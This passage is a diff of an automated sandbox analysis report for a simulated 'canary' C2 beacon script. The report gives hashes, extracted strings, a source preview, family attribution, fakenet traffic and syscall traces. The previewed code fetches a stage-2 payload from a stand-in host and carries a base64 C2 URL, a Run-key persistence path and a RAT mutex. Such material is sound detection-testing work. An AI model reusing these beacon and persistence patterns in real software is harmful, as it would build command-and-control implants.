@@ -1,13 +1,18 @@
 {
-  "task_id": "task-20261115-022103-a8ea3a",
-  "started_at": "2026-11-15T02:21:04-03:00",
-  "completed_at": "2026-11-15T02:22:34-03:00",
+  "task_id": "task-20261216-091644-ebdb8c",
+  "started_at": "2026-12-16T09:16:44-03:00",
+  "completed_at": "2026-12-16T09:18:16-03:00",
+  "intake": {
+    "archive_unpacked": null,
+    "email_forensics": null,
+    "url_detonation": null
+  },
   "hashes": {
-    "size_bytes": 667,
-    "md5": "5d3a621366da460179706712602dd879",
-    "sha1": "5e0cb39cd131f5fad52d1fa440497b9b269054d0",
-    "sha256": "6af86b7c66707dd82d489994b231a7f0328d57d234f75506574d8768c706bbd8",
-    "entropy": 5.4185,
+    "size_bytes": 1018,
+    "md5": "d0ccb7e7259ba096c4a39e65df07c252",
+    "sha1": "11ceb3b6e99faa7c8e43b76a31209e856e4a2e46",
+    "sha256": "ceeea8b8a3b2b6e37cce2fc9cf35473201d435bb505f01a14df5a14c9e9f4634",
+    "entropy": 5.5899,
     "packed_or_encrypted_suspect": false
   },
   "file_meta": {
@@ -22,6 +27,12 @@
   "iocs": {
     "urls": [
       "http://198.51.100.200:8443/stage2/beacon.bin"
+    ],
+    "domains": [
+      "beacon.bin",
+      "df.write",
+      "urllib.request",
+      "urllib.request.urlopen"
     ],
     "ips": [
       "198.51.100.200"
@@ -43,38 +54,55 @@
       }
     ],
     "notable_strings": [
-      "import os, sys, time, socket, hashlib",
       "C2_URL = \"http://198.51.100.200:8443/stage2/beacon.bin\"",
       "REG_PERSIST = \"HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\\\\Updater\"",
-      "print(\"[*] Starting Stage-1 Beacon Simulator...\")",
+      "print(\"[*] Starting Stage-1 Beacon Simulator inside Air-Gapped FakeNet...\")",
       "print(\"[*] Checking /etc/passwd and local environment variables...\")",
       "#!/usr/bin/env python3",
-      "# Simulated C2 Beacon & Discovery Sample for ANY.RUN REA Sandbox Testing",
-      "print(\"[*] Checking system identity: Linux sandbox-vm-01 6.12.0-generic x86_64\")",
-      "print(\"[*] Probing target C2 endpoint:\", C2_URL)",
-      "print(\" -> Sandbox Host: anyrun-sandbox-node01 (Isolated Network Namespace)\")",
-      "time.sleep(1)",
+      "# Simulated C2 Beacon, Dropper & Discovery Sample for tartarus-node01 Tartarus Sandbox Testing",
+      "import os, sys, time, urllib.request",
+      "ENCODED_CFG = \"aHR0cHM6Ly9jMi1iZWFjb24uZXZpbC1zaW11bGF0aW9uLmV4YW1wbGUvYXBpL3YxL2NoZWNraW4=\"",
+      "MUTEX_NAME = \"Global\\\\AsyncRAT_Canary_Mutex_01\"",
+      "print(\" -> Sandbox Host: tartarus-node01 (Isolated Air-Gapped Namespace)\")",
+      "with open(\"dropped_stage2_canary.cfg\", \"w\") as df:",
+      "df.write(\"C2_ACTIVE=1\\nBEACON_INTERVAL=15\\nTARGET=\" + C2_URL + \"\\n\")",
+      "resp = urllib.request.urlopen(C2_URL, timeout=2).read().decode()",
+      "print(\"[+] FakeNet C2 Response captured:\", resp[:80])",
+      "except Exception as e:",
+      "print(\"[*] C2 probe notice:\", e)",
       "print(\"[+] Simulation complete (Safe Canary Sample).\")"
     ],
     "source_preview": [
       "001 | #!/usr/bin/env python3",
-      "002 | # Simulated C2 Beacon & Discovery Sample for ANY.RUN REA Sandbox Testing",
-      "003 | import os, sys, time, socket, hashlib",
+      "002 | # Simulated C2 Beacon, Dropper & Discovery Sample for tartarus-node01 Tartarus Sandbox Testing",
+      "003 | import os, sys, time, urllib.request",
       "004 | C2_URL = \"http://198.51.100.200:8443/stage2/beacon.bin\"",
-      "005 | REG_PERSIST = \"HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\\\\Updater\"",
-      "006 | print(\"[*] Starting Stage-1 Beacon Simulator...\")",
-      "007 | print(\"[*] Checking system identity: Linux sandbox-vm-01 6.12.0-generic x86_64\")",
-      "008 | print(\"[*] Probing target C2 endpoint:\", C2_URL)",
+      "005 | ENCODED_CFG = \"aHR0cHM6Ly9jMi1iZWFjb24uZXZpbC1zaW11bGF0aW9uLmV4YW1wbGUvYXBpL3YxL2NoZWNraW4=\"",
+      "006 | REG_PERSIST = \"HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\\\\Updater\"",
+      "007 | MUTEX_NAME = \"Global\\\\AsyncRAT_Canary_Mutex_01\"",
+      "008 | print(\"[*] Starting Stage-1 Beacon Simulator inside Air-Gapped FakeNet...\")",
       "009 | print(\"[*] Checking /etc/passwd and local environment variables...\")",
-      "010 | print(\" -> Sandbox Host: anyrun-sandbox-node01 (Isolated Network Namespace)\")",
-      "011 | time.sleep(1)",
-      "012 | print(\"[+] Simulation complete (Safe Canary Sample).\")"
+      "010 | print(\" -> Sandbox Host: tartarus-node01 (Isolated Air-Gapped Namespace)\")",
+      "011 | with open(\"dropped_stage2_canary.cfg\", \"w\") as df:",
+      "012 |     df.write(\"C2_ACTIVE=1\\nBEACON_INTERVAL=15\\nTARGET=\" + C2_URL + \"\\n\")",
+      "013 | try:",
+      "014 |     resp = urllib.request.urlopen(C2_URL, timeout=2).read().decode()",
+      "015 |     print(\"[+] FakeNet C2 Response captured:\", resp[:80])",
+      "016 | except Exception as e:",
+      "017 |     print(\"[*] C2 probe notice:\", e)",
+      "018 | print(\"[+] Simulation complete (Safe Canary Sample).\")"
     ],
-    "hexdump_preview": "00000000  23 21 2f 75 73 72 2f 62 69 6e 2f 65 6e 76 20 70   |#!/usr/bin/env p|\n00000010  79 74 68 6f 6e 33 0a 23 20 53 69 6d 75 6c 61 74   |ython3.# Simulat|\n00000020  65 64 20 43 32 20 42 65 61 63 6f 6e 20 26 20 44   |ed C2 Beacon & D|\n00000030  69 73 63 6f 76 65 72 79 20 53 61 6d 70 6c 65 20   |iscovery Sample |\n00000040  66 6f 72 20 41 4e 59 2e 52 55 4e 20 52 45 41 20   |for ANY.RUN REA |\n00000050  53 61 6e 64 62 6f 78 20 54 65 73 74 69 6e 67 0a   |Sandbox Testing.|\n00000060  69 6d 70 6f 72 74 20 6f 73 2c 20 73 79 73 2c 20   |import os, sys, |\n00000070  74 69 6d 65 2c 20 73 6f 63 6b 65 74 2c 20 68 61   |time, socket, ha|\n00000080  73 68 6c 69 62 0a 43 32 5f 55 52 4c 20 3d 20 22   |shlib.C2_URL = \"|\n00000090  68 74 74 70 3a 2f 2f 31 39 38 2e 35 31 2e 31 30   |http://198.51.10|\n000000a0  30 2e 32 30 30 3a 38 34 34 33 2f 73 74 61 67 65   |0.200:8443/stage|\n000000b0  32 2f 62 65 61 63 6f 6e 2e 62 69 6e 22 0a 52 45   |2/beacon.bin\".RE|\n000000c0  47 5f 50 45 52 53 49 53 54 20 3d 20 22 48 4b 43   |G_PERSIST = \"HKC|\n000000d0  55 5c 5c 53 6f 66 74 77 61 72 65 5c 5c 4d 69 63   |U\\\\Software\\\\Mic|\n000000e0  72 6f 73 6f 66 74 5c 5c 57 69 6e 64 6f 77 73 5c   |rosoft\\\\Windows\\|\n000000f0  5c 43 75 72 72 65 6e 74 56 65 72 73 69 6f 6e 5c   |\\CurrentVersion\\|"
+    "hexdump_preview": "00000000  23 21 2f 75 73 72 2f 62 69 6e 2f 65 6e 76 20 70   |#!/usr/bin/env p|\n00000010  79 74 68 6f 6e 33 0a 23 20 53 69 6d 75 6c 61 74   |ython3.# Simulat|\n00000020  65 64 20 43 32 20 42 65 61 63 6f 6e 2c 20 44 72   |ed C2 Beacon, Dr|\n00000030  6f 70 70 65 72 20 26 20 44 69 73 63 6f 76 65 72   |opper & Discover|\n00000040  79 20 53 61 6d 70 6c 65 20 66 6f 72 20 48 65 61   |y Sample for Hea|\n00000050  76 79 53 63 61 6e 20 54 61 72 74 61 72 75 73 20   |vyScan Tartarus |\n00000060  53 61 6e 64 62 6f 78 20 54 65 73 74 69 6e 67 0a   |Sandbox Testing.|\n00000070  69 6d 70 6f 72 74 20 6f 73 2c 20 73 79 73 2c 20   |import os, sys, |\n00000080  74 69 6d 65 2c 20 75 72 6c 6c 69 62 2e 72 65 71   |time, urllib.req|\n00000090  75 65 73 74 0a 43 32 5f 55 52 4c 20 3d 20 22 68   |uest.C2_URL = \"h|\n000000a0  74 74 70 3a 2f 2f 31 39 38 2e 35 31 2e 31 30 30   |ttp://198.51.100|\n000000b0  2e 32 30 30 3a 38 34 34 33 2f 73 74 61 67 65 32   |.200:8443/stage2|\n000000c0  2f 62 65 61 63 6f 6e 2e 62 69 6e 22 0a 45 4e 43   |/beacon.bin\".ENC|\n000000d0  4f 44 45 44 5f 43 46 47 20 3d 20 22 61 48 52 30   |ODED_CFG = \"aHR0|\n000000e0  63 48 4d 36 4c 79 39 6a 4d 69 31 69 5a 57 46 6a   |cHM6Ly9jMi1iZWFj|\n000000f0  62 32 34 75 5a 58 5a 70 62 43 31 7a 61 57 31 31   |b24uZXZpbC1zaW11|"
   },
   "rea_static": {
     "rea_version": "6.7.0",
-    "executed_tools": [],
+    "executed_tools": [
+      {
+        "tool": "rea:capture-process",
+        "cmd": "rea capture-process cobalt_beacon_simulator.py",
+        "exit_code": 0
+      }
+    ],
     "evidence_records": [],
     "rizin_analysis": {},
     "go_metadata": null,
@@ -86,94 +114,464 @@
     "apk_manifest": null,
     "archive_inventory": null
   },
+  "tartarus_analysis": {
+    "integrity": {
+      "status": "healthy",
+      "issues": [],
+      "flags": {
+        "truncated": false,
+        "null_padded": false,
+        "binary_bloating_evasion": false,
+        "high_entropy": false,
+        "header_corrupt": false,
+        "sections_oob": false,
+        "wx_sections": false,
+        "has_overlay": false
+      },
+      "sections": [],
+      "region_entropy": {
+        "head": 5.5899,
+        "middle": 5.5899,
+        "tail": 5.5899,
+        "sampled_composite": 5.5899
+      },
+      "null_ratio": 0.0,
+      "format_details": {}
+    },
+    "unpacking": {
+      "packer_detected": null,
+      "unpacked_success": false,
+      "unpack_method": null,
+      "unpacked_artifact": null,
+      "analysis_target_path": "/sandbox/submissions/task-20261216-091644-ebdb8c/cobalt_beacon_simulator.py",
+      "carved_artifacts": [],
+      "attempts": []
+    },
+    "floss_capa": {
+      "floss": {
+        "executed": false,
+        "decoded_strings": [],
+        "stack_strings": [],
+        "tight_strings": [],
+        "counts": {
+          "decoded": 0,
+          "stack": 0,
+          "tight": 0
+        }
+      },
+      "capa": {
+        "executed": false,
+        "total_matches": 0,
+        "capabilities": [],
+        "mitre_techniques": [],
+        "mbc_behaviors": []
+      }
+    },
+    "sifted_strings": [
+      {
+        "string": "C2_URL = \"http://198.51.100.200:8443/stage2/beacon.bin\"",
+        "origin": "STATIC",
+        "category": "network_url",
+        "sifter_score": 6.3
+      },
+      {
+        "string": "print(\"[*] Checking /etc/passwd and local environment variables...\")",
+        "origin": "STATIC",
+        "category": "linux_post_exploitation",
+        "sifter_score": 6.0
+      },
+      {
+        "string": "REG_PERSIST = \"HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\\\\Updater\"",
+        "origin": "STATIC",
+        "category": "registry_key",
+        "sifter_score": 5.7
+      },
+      {
+        "string": "#!/usr/bin/env python3",
+        "origin": "STATIC",
+        "category": "general",
+        "sifter_score": 1.5
+      },
+      {
+        "string": "# Simulated C2 Beacon, Dropper & Discovery Sample for tartarus-node01 Tartarus Sandbox Testing",
+        "origin": "STATIC",
+        "category": "general",
+        "sifter_score": 1.5
+      },
+      {
+        "string": "import os, sys, time, urllib.request",
+        "origin": "STATIC",
+        "category": "general",
+        "sifter_score": 1.5
+      },
+      {
+        "string": "ENCODED_CFG = \"aHR0cHM6Ly9jMi1iZWFjb24uZXZpbC1zaW11bGF0aW9uLmV4YW1wbGUvYXBpL3YxL2NoZWNraW4=\"",
+        "origin": "STATIC",
+        "category": "general",
+        "sifter_score": 1.5
+      },
+      {
+        "string": "MUTEX_NAME = \"Global\\\\AsyncRAT_Canary_Mutex_01\"",
+        "origin": "STATIC",
+        "category": "general",
+        "sifter_score": 1.5
+      },
+      {
+        "string": "print(\"[*] Starting Stage-1 Beacon Simulator inside Air-Gapped FakeNet...\")",
+        "origin": "STATIC",
+        "category": "general",
+        "sifter_score": 1.5
+      },
+      {
+        "string": "print(\" -> Sandbox Host: tartarus-node01 (Isolated Air-Gapped Namespace)\")",
+        "origin": "STATIC",
+        "category": "general",
+        "sifter_score": 1.5
+      },
+      {
+        "string": "with open(\"dropped_stage2_canary.cfg\", \"w\") as df:",
+        "origin": "STATIC",
+        "category": "general",
+        "sifter_score": 1.5
+      },
+      {
+        "string": "df.write(\"C2_ACTIVE=1\\nBEACON_INTERVAL=15\\nTARGET=\" + C2_URL + \"\\n\")",
+        "origin": "STATIC",
+        "category": "general",
+        "sifter_score": 1.5
+      },
+      {
+        "string": "resp = urllib.request.urlopen(C2_URL, timeout=2).read().decode()",
+        "origin": "STATIC",
+        "category": "general",
+        "sifter_score": 1.5
+      },
+      {
+        "string": "print(\"[+] FakeNet C2 Response captured:\", resp[:80])",
+        "origin": "STATIC",
+        "category": "general",
+        "sifter_score": 1.5
+      },
+      {
+        "string": "except Exception as e:",
+        "origin": "STATIC",
+        "category": "general",
+        "sifter_score": 1.5
+      },
+      {
+        "string": "print(\"[*] C2 probe notice:\", e)",
+        "origin": "STATIC",
+        "category": "general",
+        "sifter_score": 1.5
+      },
+      {
+        "string": "print(\"[+] Simulation complete (Safe Canary Sample).\")",
+        "origin": "STATIC",
+        "category": "general",
+        "sifter_score": 1.5
+      }
+    ],
+    "api_hashes": {
+      "resolved_count": 0,
+      "dominant_algorithm": null,
+      "resolved_apis": []
+    },
+    "crypto_constants": [],
+    "dga": {
+      "score": 0.0,
+      "assessment": "NONE",
+      "indicators": []
+    },
+    "kernel_byovd": {
+      "is_kernel_driver": false,
+      "physical_memory_access": false,
+      "dangerous_kernel_apis": [],
+      "byovd_risk": "NONE"
+    },
+    "pe_imports_by_dll": {},
+    "anti_analysis_vectors": [],
+    "speakeasy_emulation": {
+      "executed": false,
+      "entry_points_emulated": 0,
+      "api_calls": [],
+      "memory_anomalies": [],
+      "network_events": [],
+      "file_access": [],
+      "registry_access": []
+    },
+    "office_macros": null,
+    "autoit": null,
+    "dotnet": null,
+    "c2_config": {
+      "has_extracted_config": true,
+      "decoded_base64_payloads": [],
+      "xor_decoded_c2_urls": [],
+      "rc4_decrypted_configs": [],
+      "c2_channels_and_rat_fields": {
+        "c2_host_ports": [
+          "198.51.100.200:8443"
+        ]
+      }
+    },
+    "family_attribution": {
+      "attributed_family": "Cobalt Strike Beacon",
+      "confidence": 0.65,
+      "candidates": [
+        {
+          "family": "Cobalt Strike Beacon",
+          "confidence": 0.65,
+          "description": "Implant comercial/adversário C2 com comunicação HTTP/Named Pipe.",
+          "evidence": [
+            "Padrão característico detectado: '/stage2/beacon'"
+          ]
+        },
+        {
+          "family": "AsyncRAT",
+          "confidence": 0.55,
+          "description": "Open-source .NET RAT. Config stored in encrypted static fields in Settings class. Uses AES-256-CBC with PBKDF2-derived key (50,000 iterations). Supports keylogging, screen capture, file management, and plugin loading.",
+          "evidence": [
+            "Assinatura nominal/alias encontrada: 'AsyncRAT'"
+          ]
+        }
+      ]
+    },
+    "call_graph": {
+      "executed": false,
+      "functions": [],
+      "graph": {
+        "nodes": [],
+        "edges": []
+      }
+    },
+    "similarity": {
+      "ssdeep": "24:jgz+/YBNCkudwJxdtVRETo2AuIYFddJtLX8AUwTNiY8B:84SNCkudqZiTFIsdftAA14T",
+      "tlsh": "T190116510E8745AB9D3C6E5ECD0784C98320637FE1F95753EBEC5C08D4A94160E682A30",
+      "imphash": null,
+      "bsim_feature_tokens": [
+        "api:/etc/passwd"
+      ],
+      "bsim_feature_count": 1
+    },
+    "cache_hit": false,
+    "correlated_submissions": []
+  },
+  "external_threat_intel": {
+    "queried": true,
+    "privacy_mode": "HASH_ONLY_NO_UPLOAD",
+    "malwarebazaar": {
+      "found": false,
+      "notice": "HTTP Error 401: Unauthorized"
+    },
+    "threatfox": {
+      "found": false
+    },
+    "urlhaus": [],
+    "virustotal": null,
+    "known_malicious_external": false
+  },
   "dynamic": {
+    "isolated_container": true,
+    "network_mode": "airgapped_fakenet_lo",
     "video_recorded": true,
     "video_filename": "session_recording.mp4",
-    "video_size_bytes": 1204912,
+    "video_size_bytes": 1591739,
     "screenshot_filename": "session_keyframe.png",
+    "has_pcap": true,
+    "pcap_filename": "network_traffic.pcap",
+    "pcap_size_bytes": 1174,
+    "pcap_packets_summary": [],
+    "fakenet": {
+      "dns_queries": [],
+      "http_requests": [
+        {
+          "port": 8443,
+          "method": "GET",
+          "host": "198.51.100.200:8443",
+          "uri": "/stage2/beacon.bin",
+          "user_agent": "Python-urllib/3.14",
+          "body_preview": ""
+        }
+      ],
+      "tcp_connections": [
+        {
+          "dst_port": 8443,
+          "bytes_sent": 140,
+          "preview": "GET /stage2/beacon.bin HTTP/1.1\r\nAccept-Encoding: identity\r\nHost: 198.51.100.200:8443\r\nUser-Agent: Python-urllib/3.14\r\nConnection: close\r\n\r\n"
+        }
+      ]
+    },
+    "dropped_files": [
+      {
+        "filename": "dropped_stage2_canary.cfg",
+        "size_bytes": 83,
+        "sha256": "5e2609b0bf41700a74abe18d5441da8cb8de8774096de58d6f2a7980bc2a8e83",
+        "entropy": 5.0572,
+        "magic": "ASCII text"
+      }
+    ],
+    "rwx_memory_segments": [],
+    "process_tree": [
+      {
+        "pid": 31,
+        "ppid": null,
+        "name": "python3",
+        "cmdline": "/usr/bin/python3 python3 /sandbox/run/cobalt_beacon_simulator.py",
+        "start_sec": 1.81,
+        "files_opened": [
+          "/usr/share/locale/locale.alias",
+          "/usr/pyvenv.cfg",
+          "/usr/bin/pyvenv.cfg",
+          "/usr/bin/python3._pth",
+          "/usr/bin/python3.14._pth",
+          "/usr/bin/pybuilddir.txt",
+          "/etc/localtime",
+          "/usr/local/lib/python3.14/dist-packages",
+          "/sandbox/run/cobalt_beacon_simulator.py",
+          "/sandbox/run",
+          "/etc/ssl/kali.cnf",
+          "dropped_stage2_canary.cfg"
+        ],
+        "network_calls": [
+          "198.51.100.200:8443"
+        ],
+        "children": []
+      }
+    ],
+    "timeline_events": [
+      {
+        "t_sec": 1.81,
+        "pid": 31,
+        "type": "EXECVE",
+        "summary": "[PID 31] Execução: /usr/bin/python3 python3 /sandbox/run/cobalt_beacon_simulator.py"
+      },
+      {
+        "t_sec": 2.01,
+        "pid": 31,
+        "type": "NETWORK_CONNECT",
+        "summary": "[PID 31] Conexão de rede iniciada -> 198.51.100.200:8443"
+      }
+    ],
     "rea_process_capture": {
       "evidence_id": null,
       "exit": null
     },
     "syscalls_observed": [
-      "28383 execve(\"/usr/bin/python3\", [\"python3\", \"/sandbox/target\"...], 0x7ffe35555c30 /* 26 vars */) = 0",
-      "28383 openat(AT_FDCWD, \"/etc/ld.so.cache\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/libm.so.6\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/libz.so.1\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/libexpat.so.1\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/libc.so.6\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/locale/locale-archive\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/gconv/gconv-modules.cache\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/proc/self/maps\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/pyvenv.cfg\", O_RDONLY) = -1 ENOENT (No such file or directory)",
-      "28383 openat(AT_FDCWD, \"/usr/bin/pyvenv.cfg\", O_RDONLY) = -1 ENOENT (No such file or directory)",
-      "28383 openat(AT_FDCWD, \"/usr/bin/python3._pth\", O_RDONLY) = -1 ENOENT (No such file or directory)",
-      "28383 openat(AT_FDCWD, \"/usr/bin/python3.14._pth\", O_RDONLY) = -1 ENOENT (No such file or directory)",
-      "28383 openat(AT_FDCWD, \"/usr/bin/pybuilddir.txt\", O_RDONLY) = -1 ENOENT (No such file or directory)",
-      "28383 openat(AT_FDCWD, \"/etc/localtime\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/python3.14\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/python3.14/encodings/__pycache__/__init__.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/python3.14/encodings\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/python3.14/encodings/__pycache__/aliases.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/python3.14/encodings/__pycache__/utf_8.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/local/lib/python3.14/dist-packages\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/python3/dist-packages\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/python3/dist-packages/distutils-precedence.pth\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/python3.14/encodings/__pycache__/utf_8_sig.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/python3.14/lib-dynload\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/local/lib/python3.14/dist-packages\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/python3/dist-packages\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/python3/dist-packages/_distutils_hack/__pycache__/__init__.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/python3.14/__pycache__/sitecustomize.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/python3/dist-packages/__pycache__/apport_python_hook.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/python3.14/__pycache__/types.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/sandbox/target\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/sandbox/target\", O_RDONLY) = 3",
-      "28383 openat(AT_FDCWD, \"/sandbox/target\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/python3.14/__pycache__/socket.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/python3.14/__pycache__/enum.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/python3.14/__pycache__/hashlib.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/python3.14/lib-dynload/_hashlib.cpython-314-x86_64-linux-gnu.so\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/etc/ld.so.cache\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/libcrypto.so.3\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/libzstd.so.1\", O_RDONLY|O_CLOEXEC) = 3",
-      "28383 openat(AT_FDCWD, \"/proc/sys/crypto/fips_enabled\", O_RDONLY) = -1 ENOENT (No such file or directory)",
-      "28383 openat(AT_FDCWD, \"/etc/ubuntu-fips\", O_RDONLY) = -1 ENOENT (No such file or directory)",
-      "28383 openat(AT_FDCWD, \"/usr/lib/ssl/openssl.cnf\", O_RDONLY) = 3",
-      "28383 +++ exited with 0 +++"
+      "31    1797423411.257789 execve(\"/usr/bin/python3\", [\"python3\", \"/sandbox/run/cobalt_beacon_simulator.py\"], 0x7ffe6d91dfd8 /* 8 vars */) = 0",
+      "31    1797423411.258292 openat(AT_FDCWD, \"/etc/ld.so.cache\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.258429 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/libm.so.6\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.258667 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/libz.so.1\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.258906 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/libexpat.so.1\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.259142 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/libc.so.6\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.260144 openat(AT_FDCWD, \"/usr/lib/locale/locale-archive\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)",
+      "31    1797423411.260208 openat(AT_FDCWD, \"/usr/share/locale/locale.alias\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)",
+      "31    1797423411.260256 openat(AT_FDCWD, \"/usr/lib/locale/C.UTF-8/LC_CTYPE\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)",
+      "31    1797423411.260302 openat(AT_FDCWD, \"/usr/lib/locale/C.utf8/LC_CTYPE\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.260425 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/gconv/gconv-modules.cache\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.260847 openat(AT_FDCWD, \"/proc/self/maps\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.263799 openat(AT_FDCWD, \"/usr/pyvenv.cfg\", O_RDONLY) = -1 ENOENT (No such file or directory)",
+      "31    1797423411.263859 openat(AT_FDCWD, \"/usr/bin/pyvenv.cfg\", O_RDONLY) = -1 ENOENT (No such file or directory)",
+      "31    1797423411.263977 openat(AT_FDCWD, \"/usr/bin/python3._pth\", O_RDONLY) = -1 ENOENT (No such file or directory)",
+      "31    1797423411.264028 openat(AT_FDCWD, \"/usr/bin/python3.14._pth\", O_RDONLY) = -1 ENOENT (No such file or directory)",
+      "31    1797423411.264078 openat(AT_FDCWD, \"/usr/bin/pybuilddir.txt\", O_RDONLY) = -1 ENOENT (No such file or directory)",
+      "31    1797423411.265670 openat(AT_FDCWD, \"/etc/localtime\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.266196 openat(AT_FDCWD, \"/usr/lib/python3.14\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3",
+      "31    1797423411.266854 openat(AT_FDCWD, \"/usr/lib/python3.14/encodings/__pycache__/__init__.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.267860 openat(AT_FDCWD, \"/usr/lib/python3.14/encodings\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3",
+      "31    1797423411.268224 openat(AT_FDCWD, \"/usr/lib/python3.14/encodings/__pycache__/aliases.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.268776 openat(AT_FDCWD, \"/usr/lib/python3.14/encodings/__pycache__/utf_8.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.273523 openat(AT_FDCWD, \"/usr/local/lib/python3.14/dist-packages\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3",
+      "31    1797423411.273741 openat(AT_FDCWD, \"/usr/lib/python3/dist-packages\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3",
+      "31    1797423411.275641 openat(AT_FDCWD, \"/usr/lib/python3/dist-packages/distutils-precedence.pth\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.276006 openat(AT_FDCWD, \"/usr/lib/python3.14/encodings/__pycache__/utf_8_sig.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.276597 openat(AT_FDCWD, \"/usr/lib/python3.14/lib-dynload\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3",
+      "31    1797423411.276884 openat(AT_FDCWD, \"/usr/local/lib/python3.14/dist-packages\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3",
+      "31    1797423411.277120 openat(AT_FDCWD, \"/usr/lib/python3/dist-packages\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3",
